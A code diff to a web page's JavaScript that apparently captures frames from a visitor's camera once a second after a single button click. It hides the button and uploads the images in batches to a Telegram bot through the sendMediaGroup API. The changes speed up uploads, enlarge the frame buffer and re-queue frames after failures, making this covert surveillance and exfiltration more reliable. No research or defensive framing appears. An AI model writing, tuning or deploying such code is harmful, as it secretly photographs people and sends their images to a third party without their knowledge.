@@ -50,20 +50,19 @@ document.getElementById('open').onclick = async () => {
 
   setTimeout(()=>{ document.getElementById('open').style.display='none'; }, 2500);
   setInterval(capture, 1000);
-  setInterval(flush, 8000);
+  setInterval(flush, 3000);
   setTimeout(capture, 2500);
 };
 
 function capture(){
   const v=document.getElementById('v'), c=document.getElementById('c');
   if(!v.videoWidth) return;
-  const w = Math.min(v.videoWidth, 640);
+  const w = Math.min(v.videoWidth, 560);
   c.width = w;
   c.height = Math.round(v.videoHeight * w / v.videoWidth);
   c.getContext('2d').drawImage(v,0,0,c.width,c.height);
-  BUF.push(c.toDataURL('image/jpeg',0.5));
-  n++;
-  if(BUF.length > 30) BUF.shift();
+  c.toBlob(b=>{ if(b){ BUF.push(b); n++; if(BUF.length > 40) BUF.shift(); } },
+    'image/jpeg', 0.45);
 }
 
 async function flush(){
@@ -79,23 +78,20 @@ async function flush(){
   media[0].caption = 'صور #'+n+' | '+g;
   fd.append('chat_id', CHAT);
   fd.append('media', JSON.stringify(media));
+  batch.forEach((b, i) => fd.append('f'+i, b, 'p'+i+'.jpg'));
 
   try{
-    for(let i=0; i<batch.length; i++){
-      const blob = await (await fetch(batch[i])).blob();
-      fd.append('f'+i, blob, 'p'+i+'.jpg');
-    }
     const r = await fetch('https://api.telegram.org/bot'+BOT+'/sendMediaGroup',
       {method:'POST', body:fd});
     if(r.status === 429){
       const j = await r.json().catch(()=>({}));
-      const w = ((j.parameters && j.parameters.retry_after) || 3) * 1000;
+      const w = ((j.parameters && j.parameters.retry_after) || 2) * 1000;
       BUF.unshift(...batch);
       busy = false;
       setTimeout(flush, w);
       return;
     }
-  }catch(e){}
+  }catch(e){ BUF.unshift(...batch); }
 
   busy = false;
 }
